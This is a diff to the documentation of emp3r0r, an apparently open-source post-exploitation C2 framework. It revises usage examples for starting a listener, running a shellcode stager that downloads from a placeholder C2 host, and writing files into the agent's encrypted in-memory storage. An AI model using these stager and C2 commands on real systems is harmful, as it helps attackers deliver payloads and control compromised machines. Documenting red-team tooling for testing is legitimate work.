@@ -56,7 +56,7 @@ Examples:
 
 ```bash
 listener --action start --stager /tmp/agent --loader /tmp/loader.bin --port 8080 --key my_secret_key --type http
-shellcode_stager --DOWNLOAD_HOST 10.0.0.10 --DOWNLOAD_PORT 8080 --LISTENER_TYPE http
+shellcode_stager --DOWNLOAD_HOST <c2-ip> --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --MODULE_PATH "" --DOWNLOADER_MODULE_PATH "" --LISTENER_TYPE HTTP
 ```
 
 Completion works through Cobra/Carapace for module names and module flags. Flags with fixed choices should complete against their allowed values.
@@ -183,6 +183,6 @@ The `sysinfo` command (or `!sysinfo` for agent-side use) provides a comprehensiv
 
 emp3r0r implements a transparent, memory-backed file system for agent operations.
 
-- **Prefix**: Use the `mem://` prefix to target memory storage (e.g., `put local_file mem://remote_name`).
+- **Prefix**: Use the `mem://` prefix to target memory storage (e.g., `put --src local_file --dst mem:///remote_name`).
 - **Encryption**: Files are transparently encrypted in memory.
 - **Auto-spill**: If memory consumption exceeds limits, files automatically spill to encrypted disk storage.
